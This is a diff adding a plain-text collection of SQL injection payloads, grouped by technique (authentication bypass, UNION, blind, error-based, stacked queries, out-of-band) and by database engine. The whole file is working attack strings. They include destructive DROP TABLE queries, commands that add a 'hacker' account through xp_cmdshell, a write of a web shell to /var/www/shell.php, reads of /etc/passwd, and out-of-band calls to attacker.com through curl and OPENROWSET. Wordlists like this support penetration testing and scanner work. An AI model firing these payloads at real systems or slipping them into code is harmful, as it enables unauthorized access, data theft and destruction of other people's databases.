@@ -1,0 +1,119 @@
+# SQL Injection Payloads Collection
+# =================================
+# Comprehensive list of SQL injection attack vectors
+
+# Basic Authentication Bypass
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' #
+' OR '1'='1'/*
+" OR "1"="1
+" OR "1"="1" --
+admin' --
+admin' #
+admin'/*
+' or 1=1--
+' or 1=1#
+' or 1=1/*
+') or '1'='1
+") or "1"="1
+') or ('1'='1
+") or ("1"="1
+
+# UNION-based SQLi
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT username,password FROM users--
+1 UNION SELECT NULL--
+1 UNION ALL SELECT NULL--
+1 UNION ALL SELECT NULL,NULL--
+1' UNION SELECT NULL,NULL,NULL--
+
+# Boolean-based Blind SQLi
+' AND 1=1--
+' AND 1=2--
+' AND '1'='1
+' AND '1'='2
+1' AND 1=1--
+1' AND 1=2--
+1 AND 1=1
+1 AND 1=2
+
+# Time-based Blind SQLi
+' AND SLEEP(5)--
+1 AND SLEEP(5)--
+1'; WAITFOR DELAY '00:00:05'--
+1; SELECT pg_sleep(5)--
+1'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--
+
+# Error-based SQLi
+1 AND EXTRACTVALUE(1,CONCAT(0x7e,version()))
+1 AND UPDATEXML(1,CONCAT(0x7e,version()),1)
+1' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT table_name FROM information_schema.tables LIMIT 1)))--
+
+# Stacked Queries
+1; DROP TABLE users--
+1'; DROP TABLE users--
+1; SELECT * FROM users--
+1'; INSERT INTO users VALUES('hacker','password')--
+1; UPDATE users SET password='hacked' WHERE username='admin'--
+
+# Out-of-band SQLi
+1; EXEC xp_cmdshell 'ping attacker.com'--
+1'; SELECT * FROM OPENROWSET('SQLOLEDB','server=attacker.com;uid=sa;pwd=pass','SELECT 1')--
+
+# Database-specific Payloads
+
+# MySQL
+' SLEEP(5)#
+' BENCHMARK(5000000,MD5('test'))#
+' WAITFOR DELAY '00:00:05'--
+LOAD_FILE('/etc/passwd')
+INTO OUTFILE '/var/www/shell.php'
+
+# PostgreSQL
+1; COPY (SELECT '') TO PROGRAM 'curl http://attacker.com'
+1; CREATE TABLE cmd_exec(cmd_output text)
+1; COPY cmd_exec FROM PROGRAM 'id'
+' || (SELECT CASE WHEN (1=1) THEN 'true' ELSE 'false' END) || '
+
+# Microsoft SQL Server
+1; EXEC xp_cmdshell 'whoami'
+1'; EXEC xp_cmdshell 'net user hacker pass /ADD'--
+1'; OPENROWSET('SQLOLEDB','server=attacker.com;uid=sa;pwd=pass','SELECT 1')--
+1'; WAITFOR DELAY '00:00:05'--
+
+# Oracle
+'||(SELECT CASE WHEN (1=1) THEN 'true' ELSE 'false' END FROM dual)--
+1 UNION SELECT CHR(65)||CHR(66)||CHR(67) FROM dual--
+' OR '1'=(SELECT (CASE WHEN (1=1) THEN 1 ELSE (SELECT 1 UNION SELECT 2) END))--
+
+# System Table Enumeration
+
+# MySQL
+SELECT table_name FROM information_schema.tables
+SELECT column_name FROM information_schema.columns WHERE table_name='users'
+SELECT username,password FROM users
+
+# PostgreSQL
+SELECT tablename FROM pg_catalog.pg_tables
+SELECT attname FROM pg_attribute WHERE attrelid = (SELECT oid FROM pg_class WHERE relname='users')
+
+# SQL Server
+SELECT name FROM sysobjects WHERE xtype='U'
+SELECT name FROM syscolumns WHERE id = (SELECT id FROM sysobjects WHERE name = 'users')
+
+# Encoding Variations
+%27%20OR%20%271%27%3D%271
+%22%20OR%20%221%22%3D%221
+%3B%20DROP%20TABLE%20users--
+%75%6E%69%6F%6E%20%73%65%6C%65%63%74
+
+# Comments
+admin'--
+admin' #
+admin'/*
+admin'--
+'/**/OR/**/1=1
+'/**/UNION/**/SELECT/**/
